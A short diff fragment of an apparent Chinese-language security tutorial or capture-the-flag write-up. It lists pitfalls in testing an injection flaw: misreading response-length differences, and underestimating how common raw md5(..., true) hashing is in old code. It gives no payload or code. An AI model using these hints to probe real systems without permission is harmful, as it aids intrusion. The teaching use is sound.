+<p><strong>不报错的响应和报错响应长度不同，容易误判成“差一点就中”。</strong>实际那只是页面渲染差异，<strong>真正的信号是浏览器弹窗内容变了。</strong></p>
+<p><strong>④ 以为 <code>md5(..., true)</code> 很罕见</strong></p>
+<p><strong>很多老代码为了省存储用 raw 模式，这不是刻意为之的漏洞，是“图省事”留下的。</strong></p>
 </details>
 
 
